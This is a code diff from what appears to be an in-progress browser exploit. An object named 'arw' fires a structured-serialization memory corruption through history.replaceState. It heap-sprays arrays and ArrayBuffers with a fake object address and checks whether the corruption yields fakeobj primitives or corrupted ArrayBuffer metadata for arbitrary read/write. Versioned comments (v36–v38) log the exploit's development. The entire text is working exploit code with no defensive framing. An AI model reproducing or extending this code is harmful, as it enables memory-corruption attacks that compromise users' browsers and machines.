@@ -443,15 +443,10 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- TWO-CONFIG SSV TEST (v37) ---
-    // v36: number filler PREVENTS SSV from firing! Must use {} filler.
-    // v30: BigInt value DOES affect c[2] (BI=1→object, BI=big64→number).
-    //
-    // Config 1: 256KB ABs, BigInt = fake_addr value, {} filler
-    //   → If BigInt data maps to c[2], fake_addr bytes → fakeobj!
-    // Config 2: 512KB ABs, BigInt(1), {} filler
-    //   → Larger ABs may shift corruption to butterfly pointer
-    //   → RISKY: may OOM. Config 1 results logged first.
+    // --- AB METADATA CORRUPTION CHECK (v38) ---
+    // v37: AB size doesn't matter. BigInt value changes c[2] but not to fake_addr.
+    // NEW: Check if SSV corrupts the INNER spray's ArrayBuffer metadata.
+    // If AB backing ptr or byteLength is corrupted, we get R/W without fakeobj!
 
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
@@ -461,135 +456,146 @@ var arw = {
       return { lo: _convU32[0], hi: _convU32[1] };
     }
 
-    function ssvDiagnostic(label, biVal, abSize) {
-      logger.info('=== ' + label + ' ===');
-      var corrupted = null;
-      for (var att = 0; att < 5; att++) {
-        try {
-          var crafted = new Array(0x10000);
-          var sprayLen = crafted.length - 3;
-          var spray = new Array(sprayLen);
-          spray[0] = biVal;
-          spray[1] = new ArrayBuffer(abSize);
-          spray[2] = new ArrayBuffer(abSize);
-          for (var si = 3; si < sprayLen; si++) spray[si] = {};
-          crafted[0] = spray;
-          crafted[1] = {};
-          crafted[2] = crafted;
-          crafted[crafted.length - 6] = -64000;
-          var ab1 = new Uint32Array(spray[1]);
-          var ab2 = new Uint32Array(spray[2]);
-          for (var j = 0; j < ab1.length; j += 2) {
-            ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
-          }
-          ab2.set(ab1);
-          history.replaceState(crafted, '');
-          crafted = null; spray = null; ab1 = null; ab2 = null;
-          var c = history.state;
-          history.replaceState(null, '');
-          if (c.length === 0x10000) continue;
-          corrupted = c;
-          logger.info('FIRED att=' + (att+1) + ' len=0x' + corrupted.length.toString(16));
-          break;
-        } catch(e) {
-          logger.info('att ' + (att+1) + ' err: ' + e.message);
+    logger.info('Firing SSV...');
+    var corrupted = null;
+    for (var att = 0; att < 5; att++) {
+      try {
+        var crafted = new Array(0x10000);
+        var sprayLen = crafted.length - 3;
+        var spray = new Array(sprayLen);
+        spray[0] = BigInt(1);
+        spray[1] = new ArrayBuffer(0x40000);
+        spray[2] = new ArrayBuffer(0x40000);
+        for (var si = 3; si < sprayLen; si++) spray[si] = {};
+        crafted[0] = spray;
+        crafted[1] = {};
+        crafted[2] = crafted;
+        crafted[crafted.length - 6] = -64000;
+        var ab1 = new Uint32Array(spray[1]);
+        var ab2 = new Uint32Array(spray[2]);
+        for (var j = 0; j < ab1.length; j += 2) {
+          ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
         }
+        ab2.set(ab1);
+        history.replaceState(crafted, '');
+        crafted = null; spray = null; ab1 = null; ab2 = null;
+        var c = history.state;
+        history.replaceState(null, '');
+        if (c.length === 0x10000) continue;
+        corrupted = c;
+        logger.info('FIRED att=' + (att+1) + ' len=0x' + corrupted.length.toString(16));
+        break;
+      } catch(e) {
+        logger.info('att ' + (att+1) + ' err: ' + e.message);
       }
-      if (!corrupted) {
-        logger.info(label + ': NO FIRE in 5 att');
-        return null;
-      }
+    }
+    if (!corrupted) throw new Error('SSV failed');
 
-      // Check c[0]
-      var c0 = corrupted[0];
-      var c0t = typeof c0;
-      var c0s = 'c0=' + c0t;
-      if (c0t === 'object' && c0 !== null) {
-        c0s += ' isArr=' + Array.isArray(c0);
-        try { c0s += ' addr=0x' + addrof(c0)[0].toString(16); } catch(e){}
-      } else if (c0t === 'number') {
-        var b0 = doubleBits(c0);
-        c0s += ' lo=0x' + b0.lo.toString(16) + ' hi=0x' + b0.hi.toString(16);
-      }
-      logger.info(c0s);
+    // 1. Outer array basics
+    logger.info('c[0] type=' + typeof corrupted[0] + ' isArr=' + Array.isArray(corrupted[0]));
+    logger.info('c[1] type=' + typeof corrupted[1]);
+    logger.info('c[2] type=' + typeof corrupted[2]);
 
-      // Check c[1]
-      var c1 = corrupted[1];
-      var c1t = typeof c1;
-      var c1s = 'c1=' + c1t;
-      if (c1t === 'object' && c1 !== null) {
-        try { c1s += ' addr=0x' + addrof(c1)[0].toString(16); } catch(e){}
-      } else if (c1t === 'number') {
-        var b1 = doubleBits(c1);
-        c1s += ' lo=0x' + b1.lo.toString(16) + ' hi=0x' + b1.hi.toString(16);
-      }
-      logger.info(c1s);
-
-      // Check c[2] — THE KEY
-      var c2 = corrupted[2];
-      var c2t = typeof c2;
-      var c2s = 'c2=' + c2t;
-      if (c2t === 'object' && c2 !== null) {
-        try {
-          var c2a = addrof(c2)[0];
-          c2s += ' addr=0x' + c2a.toString(16);
-          c2s += ' isSelf=' + (c2 === corrupted);
-          if (c2a.eq(fake_addr)) c2s += ' ***FAKEOBJ!!!***';
-        } catch(e) { c2s += ' addrof-err'; }
-      } else if (c2t === 'number') {
-        var b2 = doubleBits(c2);
-        c2s += ' lo=0x' + b2.lo.toString(16) + ' hi=0x' + b2.hi.toString(16);
-        if (b2.lo === fake_addr.lo && b2.hi === fake_addr.hi) c2s += ' ***BITS=FAKEADDR***';
-      }
-      logger.info(c2s);
-
-      // Check c[3] through c[9]
-      for (var ci = 3; ci <= 9; ci++) {
-        var cv = corrupted[ci];
-        if (cv !== undefined) {
-          var cvs = 'c[' + ci + ']=' + typeof cv;
-          if (typeof cv === 'object' && cv !== null) {
-            try {
-              var cva = addrof(cv)[0];
-              cvs += ' addr=0x' + cva.toString(16);
-              if (cva.eq(fake_addr)) cvs += ' ***FAKEOBJ***';
-            } catch(e){}
-          } else if (typeof cv === 'number') {
-            var bv = doubleBits(cv);
-            cvs += ' lo=0x' + bv.lo.toString(16) + ' hi=0x' + bv.hi.toString(16);
-          }
-          logger.info(cvs);
-        }
-      }
-
-      // OOB check
-      var oob = corrupted[0x10000];
-      logger.info('OOB[0x10000]=' + typeof oob +
-        (typeof oob === 'number' ? ' val=' + oob : ''));
-
-      return corrupted;
+    // 2. INNER SPRAY — the critical check
+    var innerSpray = corrupted[0];
+    if (!Array.isArray(innerSpray)) {
+      logger.info('c[0] is NOT array — butterfly pointer corrupted!');
+      throw new Error('v38 done');
     }
 
-    // CONFIG 1: 256KB ABs + BigInt(fake_addr)
-    var biFakeAddr;
-    try {
-      biFakeAddr = BigInt('0x' + fake_addr.toString(16));
-    } catch(e) {
-      biFakeAddr = BigInt(fake_addr.hi) * BigInt(0x100000000) + BigInt(fake_addr.lo);
+    logger.info('spray.length=' + innerSpray.length + ' (expect 0x' + (0x10000 - 3).toString(16) + ')');
+    if (innerSpray.length !== 0x10000 - 3) {
+      logger.info('*** SPRAY LENGTH CORRUPTED! ***');
     }
-    logger.info('BigInt(fake_addr) = ' + biFakeAddr.toString(16));
-    var r1 = ssvDiagnostic('Config1: 256KB+BI=fake_addr', biFakeAddr, 0x40000);
 
-    // CONFIG 2: 256KB ABs + BigInt with 8 raw bytes set to fake_addr
-    // This is different from Config 1 — we construct BigInt from the EXACT raw bytes
-    // The 8-byte BigInt value = fake_addr raw bytes interpreted as a large integer
-    var r2 = ssvDiagnostic('Config2: 256KB+BI=1(baseline)', BigInt(1), 0x40000);
+    // 3. Check BigInt
+    var bi = innerSpray[0];
+    logger.info('spray[0] type=' + typeof bi + ' val=' + (typeof bi === 'bigint' ? bi.toString() : String(bi)));
 
-    // CONFIG 3: 512KB ABs + BigInt(1) — OOM risk, tried last
-    logger.info('--- Config 3 may OOM ---');
-    var r3 = ssvDiagnostic('Config3: 512KB+BI=1', BigInt(1), 0x80000);
+    // 4. CHECK AB METADATA — THE KEY
+    var sab1 = innerSpray[1];
+    var sab2 = innerSpray[2];
+    var sab1isAB = sab1 instanceof ArrayBuffer;
+    var sab2isAB = sab2 instanceof ArrayBuffer;
+    logger.info('spray[1] type=' + typeof sab1 + ' isAB=' + sab1isAB +
+      (sab1isAB ? ' byteLen=0x' + sab1.byteLength.toString(16) : ''));
+    logger.info('spray[2] type=' + typeof sab2 + ' isAB=' + sab2isAB +
+      (sab2isAB ? ' byteLen=0x' + sab2.byteLength.toString(16) : ''));
 
-    throw new Error('v37 two-config SSV test complete');
+    if (sab1isAB && sab1.byteLength !== 0x40000) {
+      logger.info('*** AB1 BYTELENGTH CORRUPTED! 0x' + sab1.byteLength.toString(16) + ' vs 0x40000 ***');
+    }
+    if (sab2isAB && sab2.byteLength !== 0x40000) {
+      logger.info('*** AB2 BYTELENGTH CORRUPTED! 0x' + sab2.byteLength.toString(16) + ' vs 0x40000 ***');
+    }
+
+    // Check AB data content
+    if (sab1isAB && sab1.byteLength > 0) {
+      var u1 = new Uint32Array(sab1);
+      var ab1ok = (u1[0] === fake_addr.lo && u1[1] === fake_addr.hi);
+      logger.info('AB1[0:1]=' + u1[0].toString(16) + ',' + u1[1].toString(16) +
+        (ab1ok ? ' MATCH' : ' MISMATCH'));
+      if (!ab1ok) {
+        logger.info('*** AB1 DATA CORRUPTED ***');
+        // Find first mismatch
+        for (var ai = 0; ai < Math.min(u1.length, 20); ai++) {
+          logger.debug('AB1[' + ai + ']=0x' + u1[ai].toString(16));
+        }
+      }
+      // Check end of AB too
+      var end = u1.length - 2;
+      var abEndOk = (u1[end] === fake_addr.lo && u1[end+1] === fake_addr.hi);
+      logger.info('AB1[end]=' + u1[end].toString(16) + ',' + u1[end+1].toString(16) +
+        (abEndOk ? ' MATCH' : ' MISMATCH'));
+    }
+
+    if (sab2isAB && sab2.byteLength > 0) {
+      var u2 = new Uint32Array(sab2);
+      var ab2ok = (u2[0] === fake_addr.lo && u2[1] === fake_addr.hi);
+      logger.info('AB2[0:1]=' + u2[0].toString(16) + ',' + u2[1].toString(16) +
+        (ab2ok ? ' MATCH' : ' MISMATCH'));
+    }
+
+    // 5. Check spray element types
+    var spAnomCount = 0;
+    for (var spi = 3; spi < Math.min(innerSpray.length, 50); spi++) {
+      var spv = innerSpray[spi];
+      if (typeof spv !== 'object' || spv === null) {
+        spAnomCount++;
+        if (spAnomCount <= 3) {
+          logger.info('spray[' + spi + ']=' + typeof spv +
+            (typeof spv === 'number' ? ' val=' + spv : ''));
+        }
+      }
+    }
+    logger.info('spray anomalies (3..49): ' + spAnomCount);
+
+    // Check high indices
+    var hiIdx = [100, 1000, 10000, 32767, 65530, 65531, 65532];
+    for (var hi = 0; hi < hiIdx.length; hi++) {
+      var hv = innerSpray[hiIdx[hi]];
+      if (hv !== undefined && (typeof hv !== 'object' || hv === null)) {
+        logger.info('spray[' + hiIdx[hi] + ']=' + typeof hv);
+      }
+    }
+
+    // 6. Control value
+    var ctrl = corrupted[0xFFFA];
+    logger.info('c[0xFFFA]=' + (ctrl === undefined ? 'undefined' :
+      typeof ctrl + (typeof ctrl === 'number' ? ' val=' + ctrl : '')));
+
+    // 7. c[2] details
+    if (typeof corrupted[2] === 'object' && corrupted[2] !== null) {
+      logger.info('c[2] isSelf=' + (corrupted[2] === corrupted));
+      try {
+        logger.info('c[2] addr=0x' + addrof(corrupted[2])[0].toString(16));
+      } catch(e) {}
+    }
+
+    // 8. OOB
+    logger.info('OOB[0x10000]=' + typeof corrupted[0x10000]);
+
+    throw new Error('v38 AB metadata check complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
